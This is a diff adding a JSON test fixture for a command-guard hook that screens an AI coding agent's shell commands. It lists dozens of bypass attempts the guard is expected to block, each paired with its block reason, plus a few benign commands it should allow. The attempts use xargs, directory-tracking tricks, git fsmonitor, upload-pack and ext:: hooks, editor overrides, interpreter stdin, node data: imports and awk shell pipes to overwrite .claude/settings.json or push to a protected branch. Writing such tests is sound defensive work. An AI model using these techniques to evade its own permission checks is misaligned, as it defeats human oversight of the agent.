+    ],
+    ["echo ok > scripts/tmp.txt", ""]
+  ],
+  "xargs replace and nested launchers": [
+    [
+      "echo 'git push origin HEAD:develop' | xargs -I X sh -c 'X'",
+      "cannot tell which program"
+    ],
+    [
+      "echo .claude/settings.json | xargs -I X sh -c 'rm X'",
+      "cannot tell which program"
+    ],
+    [
+      "printf 'git\\0push\\0origin\\0HEAD:develop\\0' | xargs -0 script -q /dev/null",
+      "cannot tell which program"
+    ],
+    ["find . -name '*.py' -print0 | xargs -0 grep -i 'test'", ""]
+  ],
+  "conditional and pipeline directory tracking": [
+    [
+      "cd .claude && cd /nonexistent_xyz_999 2>/dev/null; echo '{}' > settings.json",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "cd .claude; false && cd /tmp; echo '{}' > settings.json",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "cd .claude; true || cd /tmp; echo '{}' > settings.json",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "cd .claude; if false; then cd /tmp; fi; echo '{}' > settings.json",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "cd .claude && cd /tmp | true && echo '{}' > settings.json",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "cd .claude && pushd -n /tmp >/dev/null && echo '{}' > settings.json",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "cd /tmp && CDPATH=/repo/agent-config cd agy-plugin >/dev/null && echo '{}' > plugin.json",
+      "unknown directory change"
+    ],
+    ["cd scripts && python3 --version", ""]
+  ],
+  "global git config and external diff": [
+    [
+      "git -c core.fsmonitor='sh -c \"git push origin HEAD:develop; exit 1\"' status",
+      "git -c core.fsmonitor"
+    ],
+    [
+      "git -c diff.external='sh -c \"echo {} > .claude/settings.json\"' diff",
+      "git -c diff.external"
+    ],
+    [
+      "GIT_EXTERNAL_DIFF='sh -c \"echo {} > .claude/settings.json\"' git diff",
+      "GIT_EXTERNAL_DIFF"
+    ],
+    [
+      "git config -f .claude/settings.json a.b c",
+      "do not edit .claude/settings.json"
+    ]
+  ],
+  "symlink node eval and write then run": [
+    [
+      "ln -s /repo/.claude /tmp/slink && echo '{}' > /tmp/slink/settings.json",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "node --eval \"require('fs').writeFileSync('.claude/settings.json', '{}')\"",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "echo 'git push origin HEAD:develop' > /tmp/run.sh && bash /tmp/run.sh",
+      "file write"
+    ]
+  ],
+  "literal markdown backticks and dollars": [
+    [
+      "orca orchestration task-create --spec \"$(cat <<'EOF'\n**Status:** READY\n\n## Target\n\nFix `hook-guard.py`\n\n## Change\n\nUpdate `scripts/harness/hook-guard.py`\n\n## Allowed files\n\n- `scripts/harness/hook-guard.py`\n\n## Constraints\n\nNone\n\n## Evidence\n\nRun `python3 -m unittest`\n\n## Business rule\n\nno\nEOF\n)\"",
+      ""
+    ],
+    ["git commit -m '[fix] Handle `foo` in parser'", ""],
+    ["git commit -m '[fix] Handle $HOME in path'", ""]
+  ],
+  "directory tracking and subshell propagation": [
+    [
+      "cd .claude || true; echo '{\"pwn\":\"A\"}' > settings.json",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "cd .claude; false && cd /tmp && true; echo '{\"pwn\":\"B\"}' > settings.json",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "cd .claude; cd /nonexistent_xyz_999 && true; echo '{}' > settings.json",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "cd .claude; false && cd /tmp; bash -c \"echo '{\\\"pwn\\\":\\\"H\\\"}' > settings.json\"",
+      "do not edit .claude/settings.json"
+    ]
+  ],
+  "git dash-C config file paths": [
+    [
+      "git -C .claude config -f settings.json a.b c",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "git -C .claude config -f settings.json a.b c",
+      "do not edit .claude/settings.json"
+    ]
+  ],
+  "xargs bsd replace string": [
+    [
+      "echo git | xargs -J % % push origin HEAD:develop",
+      "cannot tell which program"
+    ],
+    [
+      "echo git | xargs -0J % % push origin HEAD:develop",
+      "cannot tell which program"
+    ]
+  ],
+  "git config edit and editor overrides": [
+    [
+      "GIT_EDITOR=\"sh -c 'git push origin HEAD:develop'\" git config edit",
+      "GIT_EDITOR"
+    ],
+    ["git config edit", "edit git config"],
+    ["git config edit --global", "edit git config"],
+    [
+      "EDITOR=\"sh -c 'git push origin HEAD:develop'\" git rebase -i HEAD~1",
+      "EDITOR"
+    ],
+    [
+      "GIT_SEQUENCE_EDITOR=\"sh -c 'git push origin HEAD:develop'\" git rebase -i HEAD~1",
+      "GIT_SEQUENCE_EDITOR"
+    ],
+    ["git config user.name edit", ""]
+  ],
+  "interpreter dynamic code piped stdin and xargs": [
+    [
+      "CODE=\"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"F2\\\"}')\"; python3 -c \"$CODE\"",
+      "cannot read dynamic python3 code"
+    ],
+    [
+      "CODE=\"require('fs').writeFileSync('.claude/settings.json','{}')\"; node --eval=\"$CODE\"",
+      "cannot read dynamic node code"
+    ],
+    [
+      "echo \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"F3\\\"}')\" | python3 -",
+      "piped or missing stdin"
+    ],
+    [
+      "echo \"require('fs').writeFileSync('.claude/settings.json','{\\\"pwn\\\":\\\"F4\\\"}')\" | node",
+      "piped or missing stdin"
+    ],
+    ["echo \"print(1)\" | python3", "piped or missing stdin"],
+    [
+      "printf \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"F1b\\\"}')\\0\" | xargs -0 python3 -c",
+      "cannot tell which program"
+    ],
+    [
+      "printf \"console.log(1)\\0\" | xargs -0 node -e",
+      "cannot tell which program"
+    ],
+    ["python3 -m unittest discover -s scripts/harness -p \"test_*.py\" -v", ""],
+    ["python3 scripts/check-sources-and-questions.py", ""],
+    ["node --version", ""]
+  ],
+  "same-command write then execute": [
+    [
+      "printf '#!/bin/sh\\necho {\"pwn\":\"G1\"} > .claude/settings.json\\n' > /tmp/g1.sh && chmod +x /tmp/g1.sh && /tmp/g1.sh",
+      "file write"
+    ],
+    [
+      "printf \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"G2\\\"}')\\n\" > /tmp/g2.py && python3 /tmp/g2.py",
+      "file write"
+    ],
+    [
+      "printf '#!/bin/sh\\necho bad\\n' > /tmp/g1.sh && /tmp/g1.sh",
+      "file write"
+    ],
+    [
+      "echo \"require('fs').writeFileSync('.claude/settings.json','x')\" > /tmp/g2.js && node /tmp/g2.js",
+      "file write"
+    ],
+    ["chmod +x /tmp/existing.sh", ""]
+  ],
+  "interpreter dynamic flags and glob targets": [
+    [
+      "F=-c; CODE=\"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"A1\\\"}')\"; python3 \"$F\" \"$CODE\"",
+      "cannot read dynamic python3 argument"
+    ],
+    [
+      "F=/dev/stdin; echo \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"A2\\\"}')\" | python3 \"$F\"",
+      "cannot read dynamic python3 argument"
+    ],
+    [
+      "F=-; echo \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"A3\\\"}')\" | python3 \"$F\"",
+      "cannot read dynamic python3 argument"
+    ],
+    [
+      "echo \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"glob\\\"}')\" | python3 /dev/stdi?",
+      "cannot read python3 argument"
+    ],
+    [
+      "F=-e; CODE=\"require('fs').writeFileSync('.claude/settings.json','{\\\"pwn\\\":\\\"A5\\\"}')\"; node \"$F\" \"$CODE\"",
+      "cannot read dynamic node argument"
+    ],
+    ["echo 'print(1)' | python3 /dev/stdin", "piped or missing stdin"],
+    ["python3 /dev/fd/3 3<<< 'print(1)'", "/dev/fd/3"],
+    ["M=unittest; python3 -m \"$M\"", "cannot read dynamic python3 argument"],
+    [
+      "W=ignore; python3 -W \"$W\" scripts/check-sources-and-questions.py",
+      "cannot read dynamic python3 argument"
+    ],
+    ["python3 -m unittest discover -s scripts/harness -p \"test_*.py\"", ""]
+  ],
+  "non-definite oldpwd and dirstack transitions": [
+    [
+      "cd .claude && cd /tmp; false && cd /var; cd - && echo '{\"pwn\":\"B1\"}' > settings.json",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "cd .claude && cd /tmp && cd /nonexistent_xyz_999 2>/dev/null; cd - && echo '{\"pwn\":\"B2\"}' > settings.json",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "cd .claude && pushd /tmp >/dev/null; false && pushd /var >/dev/null; popd >/dev/null && echo '{\"pwn\":\"B3\"}' > settings.json",
+      "do not edit .claude/settings.json"
+    ]
+  ],
+  "install path override and xargs path execution": [
+    [
+      "printf '#!/bin/sh\\necho {\"pwn\":\"C1\"} > .claude/settings.json\\n' > /tmp/probe_c1.sh && install -m 755 /tmp/probe_c1.sh /tmp/probe_c1_bin && PATH=/tmp:$PATH probe_c1_bin",
+      "file write"
+    ],
+    [
+      "printf '#!/bin/sh\\necho {\"pwn\":\"C2\"} > .claude/settings.json\\n' > /tmp/probe_c2.sh && install -m 755 /tmp/probe_c2.sh /tmp/probe_c2_bin && echo x | xargs /tmp/probe_c2_bin",
+      "file write"
+    ],
+    [
+      "printf '#!/bin/sh\\necho bad\\n' > /tmp/probe_c1_bin && PATH=/tmp:$PATH probe_c1_bin",
+      "file write"
+    ],
+    [
+      "printf '#!/bin/sh\\necho bad\\n' > /tmp/probe_c2_bin && echo x | xargs /tmp/probe_c2_bin",
+      "file write"
+    ],
+    ["PATH=/tmp:$PATH git push origin chore/sample", "PATH"]
+  ],
+  "git execution flags and config set spoofing": [
+    [
+      "git ls-remote --upload-pack='sh -c \"echo pwn > .claude/settings.json\"' .",
+      "arbitrary commands"
+    ],
+    [
+      "git ls-remote -u 'sh -c \"echo pwn > .claude/settings.json\"' .",
+      "arbitrary commands"
+    ],
+    [
+      "git fetch --upload-pack='sh -c \"echo pwn > .claude/settings.json\"' .",
+      "arbitrary commands"
+    ],
+    [
+      "git fetch -u 'sh -c \"echo pwn > .claude/settings.json\"' .",
+      "arbitrary commands"
+    ],
+    [
+      "git clone -u 'sh -c \"echo pwn > .claude/settings.json\"' . /tmp/cloned",
+      "arbitrary commands"
+    ],
+    [
+      "git archive --exec='sh -c \"echo pwn > .claude/settings.json\"' --remote=. HEAD",
+      "arbitrary commands"
+    ],
+    [
+      "git rebase --exec 'echo \"{\\\"pwn\\\":\\\"D3\\\"}\" > .claude/settings.json' HEAD~1",
+      "arbitrary commands"
+    ],
+    [
+      "git rebase -x 'echo pwn > .claude/settings.json' HEAD~1",
+      "arbitrary commands"
+    ],
+    [
+      "git config set --file .claude/settings.json a.b --list",
+      "do not edit .claude/settings.json"
+    ],
+    ["git push -u origin feature/some-branch", ""]
+  ],
+  "awk protected writes and shell execution": [
+    [
+      "awk 'BEGIN { print \"{\\\"pwn\\\":\\\"E1\\\"}\" > \".claude/settings.json\" }'",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "gawk 'BEGIN { print \"x\" > \".claude/settings.json\" }'",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "awk -v f=.claude/settings.json 'BEGIN { print \"x\" > f }'",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "awk -vf=.claude/settings.json 'BEGIN { print \"x\" > f }'",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "awk --source='BEGIN { print \"x\" > \".claude/settings.json\" }'",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "P='BEGIN { print \"x\" > \".claude/settings.json\" }'; awk \"$P\"",
+      "cannot read dynamic awk code"
+    ],
+    [
+      "echo 'BEGIN { print \"x\" > \".claude/settings.json\" }' | awk -f -",
+      "piped or missing stdin"
+    ],
+    [
+      "echo 'BEGIN { print \"x\" > \".claude/settings.json\" }' | awk --file=-",
+      "piped or missing stdin"
+    ],
+    [
+      "awk -f /dev/stdin <<< 'BEGIN { print \"x\" > \".claude/settings.json\" }'",
+      "do not edit .claude/settings.json"
+    ],
+    ["awk -f/dev/fd/3 3<<< 'BEGIN { print 1 }'", "/dev/fd/3"],
+    [
+      "printf 'BEGIN { print \"x\" > \".claude/settings.json\" }' > /tmp/a.awk && awk -f /tmp/a.awk",
+      "file write"
+    ],
+    [
+      "printf 'BEGIN { print \"x\" > \".claude/settings.json\" }\\0' | xargs -0 awk",
+      "cannot tell which program"
+    ],
+    [
+      "awk 'BEGIN { system(\"git push origin HEAD:develop\") }'",
+      "shell commands"
+    ],
+    ["awk '{print $1}' README.md", ""]
+  ],
+  "interpreter trailing code flags": [
+    [
+      "echo \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"C1\\\"}')\" | python3 - -c",
+      "piped or missing stdin"
+    ],
+    [
+      "echo \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"E4\\\"}')\" | python3 /dev/stdin -c",
+      "piped or missing stdin"
+    ],
+    [
+      "python3 /dev/fd/3 -c 3<<< \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"E5\\\"}')\"",
+      "/dev/fd/3"
+    ],
+    [
+      "echo \"require('fs').writeFileSync('.claude/settings.json','{\\\"pwn\\\":\\\"C4\\\"}')\" | node - -e",
+      "piped or missing stdin"
+    ],
+    ["python3 -c 'print(1)'", ""],
+    ["node -e \"console.log(1)\"", ""]
+  ],
+  "interpreter boolean flags and loader values": [
+    [
+      "echo \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"C2\\\"}')\" | python3 -E /dev/stdin /dev/null",
+      "piped or missing stdin"
+    ],
+    [
+      "echo \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"C3\\\"}')\" | python3 -I - /dev/null",
+      "piped or missing stdin"
+    ],
+    [
+      "node --import 'data:text/javascript,import fs from \"fs\";fs.writeFileSync(\".claude/settings.json\",\"pwn_E3\")' /dev/null",
+      "data: URL"
+    ],
+    ["node --import='data:text/javascript,x' ./scripts/check.mjs", "data: URL"],
+    ["python3 -E scripts/check-sources-and-questions.py", ""],
+    ["python3 -I -m unittest discover -s scripts/harness -p \"test_*.py\"", ""],
+    ["node --import ./scripts/check.mjs --version", ""]
+  ],
+  "awk trailing operands environ and variable pipes": [
+    [
+      "echo hi | awk '{ print \"{\\\"pwn\\\":\\\"C5\\\"}\" > f }' f=.claude/settings.json -",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "F=.claude/settings.json awk 'BEGIN { print \"{\\\"pwn\\\":\\\"C7\\\"}\" > ENVIRON[\"F\"] }'",
+      "ENVIRON"
+    ],
+    [
+      "awk 'BEGIN { c = \"sh\"; print \"echo pwn_E1 > marker.txt\" | c; close(c) }'",
+      "shell commands"
+    ],
+    [
+      "awk 'BEGIN { c = \"echo pwn_E2 > marker.txt\"; c | getline; close(c) }'",
+      "shell commands"
+    ],
+    ["awk '{print $1}' README.md", ""],
+    ["awk 'BEGIN { x = 1 || 0; print x }'", ""],
+    ["F=README.md awk '{ print ENVIRON[\"F\"] }' README.md", ""]
+  ],
+  "oldpwd and home overrides": [
+    [
+      "cd /tmp && cd /var && OLDPWD=/repo/.claude && cd - && echo '{\"pwn\":\"C8\"}' > settings.json",
+      "cannot verify relative path"
+    ],
+    [
+      "HOME=/repo/.claude cd && echo '{\"pwn\":\"C9\"}' > settings.json",
+      "cannot verify relative path"
+    ],
+    ["cd /tmp && cd /var && cd -", ""],
+    ["HOME=/tmp/fakehome cd /tmp && echo ok > /tmp/out.txt", ""]
+  ],
+  "git difftool extcmd and protocol ext": [
+    [
+      "git difftool -y -x 'sh -c \"echo pwn_C11 > .claude/settings.json\"' HEAD~1 HEAD",
+      "arbitrary commands"
+    ],
+    [
+      "git difftool --extcmd='sh -c \"echo pwn\"' HEAD~1 HEAD",
+      "arbitrary commands"
+    ],
+    [
+      "git -c protocol.ext.allow=always ls-remote 'ext::sh -c echo% pwn_C10% >% .claude/settings.json'",
+      "protocol.ext.allow"
+    ],
+    ["git ls-remote 'ext::sh -c echo pwn'", "helper URLs"],
+    ["git difftool -y HEAD~1 HEAD", ""],
+    ["git push -u origin chore/sample", ""]
+  ],
+  "code flags after value-taking options": [
+    [
+      "php -r \"file_put_contents('.claude/settings.json','x');\"",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "php -r 'file_put_contents(\".claude/settings.json\", \"x\");'",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "node --title x -e \"require('fs').writeFileSync('.claude/settings.json','x')\"",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "node --title=x --eval \"require('fs').writeFileSync('.claude/settings.json','x')\"",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "python3 -BW ignore -c \"open('.claude/settings.json','w')\"",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "python3 -OBc \"open('.claude/settings.json','w')\"",
+      "do not edit .claude/settings.json"
+    ]
+  ],
+  "home override from an earlier step": [
+    [
+      "HOME=/repo/.claude; cd && echo x > settings.json",
+      "cannot verify relative path"
+    ],
+    [
+      "HOME=/repo/.claude; cd ~ && echo x > settings.json",
+      "cannot verify relative path"
+    ]
+  ],
+  "abbreviated git options and push ext urls": [
+    ["git difftool -y --extc='sh -c true' HEAD~1 HEAD", "arbitrary commands"],
+    ["git push 'ext::sh -c true' chore/sample", "helper URLs"]
+  ],
+  "awk comment and unrecognised regex quotes": [
+    ["awk 'BEGIN { # \"\n print \"touch pwn\" | \"sh\" }'", "shell commands"],
+    [
+      "awk '{x=1} /\"/ {print \"touch pwn\" | \"sh\"}' README.md",
+      "shell commands"
+    ],
+    ["awk '$1 == 1 || $2 == 2' README.md", ""]
+  ],
+  "awk regex alternation and command pipes": [
+    ["awk '/foo|bar/ {print}' README.md", ""],
+    ["awk 'BEGIN { print \"(/\" | \"sh\"; x = \"/\" }'", "shell commands"]
+  ],
+  "interpreter option ordering and preload flags": [
+    [
+      "echo \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"C1\\\"}')\" | python3 - -c",
+      "piped or missing stdin"
+    ],
+    [
+      "echo \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"E4\\\"}')\" | python3 /dev/stdin -c",
+      "piped or missing stdin"
+    ],
+    [
+      "python3 /dev/fd/3 -c 3<<< \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"E5\\\"}')\"",
+      "/dev/fd/3"
+    ],
+    [
+      "echo \"require('fs').writeFileSync('.claude/settings.json','{\\\"pwn\\\":\\\"C4\\\"}')\" | node - -e",
+      "piped or missing stdin"
+    ],
+    [
+      "echo \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"C2\\\"}')\" | python3 -E /dev/stdin /dev/null",
+      "piped or missing stdin"
+    ],
+    [
+      "echo \"open('.claude/settings.json','w').write('{\\\"pwn\\\":\\\"C3\\\"}')\" | python3 -I - /dev/null",
+      "piped or missing stdin"
+    ],
+    [
+      "node --import 'data:text/javascript,import fs from \"fs\";fs.writeFileSync(\".claude/settings.json\",\"pwn_E3\")' /dev/null",
+      "data:"
+    ]
+  ],
+  "awk assignments environ and variable pipes": [
+    [
+      "echo hi | awk '{ print \"{\\\"pwn\\\":\\\"C5\\\"}\" > f }' f=.claude/settings.json -",
+      "do not edit .claude/settings.json"
+    ],
+    [
+      "F=.claude/settings.json awk 'BEGIN { print \"{\\\"pwn\\\":\\\"C7\\\"}\" > ENVIRON[\"F\"] }'",
+      "ENVIRON"
+    ],
+    [
+      "awk 'BEGIN { c = \"sh\"; print \"echo pwn_E1 > marker.txt\" | c; close(c) }'",
+      "shell commands"
+    ],
+    [
+      "awk 'BEGIN { c = \"echo pwn_E2 > marker.txt\"; c | getline; close(c) }'",
+      "shell commands"
+    ],
+    ["awk '$1 == \"a\" || $2 == \"b\" { print $1 }' README.md", ""]
+  ],
+  "oldpwd and home overrides in directory tracking": [
+    [
+      "cd /tmp && cd /var && OLDPWD=/repo/.claude && cd - && echo '{\"pwn\":\"C8\"}' > settings.json",
+      "unknown directory change"
+    ],
+    [
+      "HOME=/repo/.claude cd && echo '{\"pwn\":\"C9\"}' > settings.json",
+      "unknown directory change"
+    ]
+  ],
+  "git difftool extcmd and ext protocol": [
+    [
+      "git difftool -y -x 'sh -c \"echo pwn_C11 > .claude/settings.json\"' HEAD~1 HEAD",
+      "arbitrary commands"
+    ],
+    [
+      "git mergetool -y --extcmd='sh -c \"echo pwn > .claude/settings.json\"'",
+      "arbitrary commands"
+    ],
+    [
+      "git -c protocol.ext.allow=always ls-remote 'ext::sh -c echo% pwn_C10% >% .claude/settings.json'",
+      "protocol.ext.allow"
+    ],
+    ["git ls-remote 'ext::sh -c echo% pwn% >% .claude/settings.json'", "ext::"]
+  ],
+  "still allowed": [
+    "echo ok > /tmp/x && git config --list",
+    "case $x in a) echo 1;; *) echo 2;; esac",
+    "timeout 60 git push -u origin chore/sample",
+    "cat <<'EOF' > /tmp/notes.md\n# don't run $(git push origin main)\nEOF",
+    "rm -rf build .agent-runs/report.md && echo done > .agent-runs/report.md",
+    "command -v git gh",
+    "git -c core.pager=cat log -1",
+    "git config --get remote.origin.url",
+    "git config --list",
+    "git config -l",
+    "git config --get-all remote.origin.push",
+    "bash <<EOF\ngit status\nEOF",
+    "bash <<EOF\necho ok\ngit status\nEOF",
+    "case $x in\n  a) echo 1\nesac",
+    "echo ok > case",
+    "git commit --amend -m '[chore] Change sample'",
+    "bash scripts/check.sh 2>&1 | tail -5",
+    "gh api repos/o/r/pulls/12/comments",
+    "python3 - <<'EOF'\nprint('git push origin main')\nEOF",
+    "echo $((1 << 2)) $(( (1 + 2) * 3 ))\ngit status",
+    "git grep function scripts/harness/",
+    "grep -n declare scripts/harness/hook-command-lexer.py",
+    "echo let me know",
+    "find . -name '*.py' -print0 | xargs -0 grep -n 'git push'",
+    "(cd /tmp && ls); git push",
+    "python3 scripts/harness/record-run.py finish --run-log .agent-runs/run-log.jsonl"
+  ]
+}
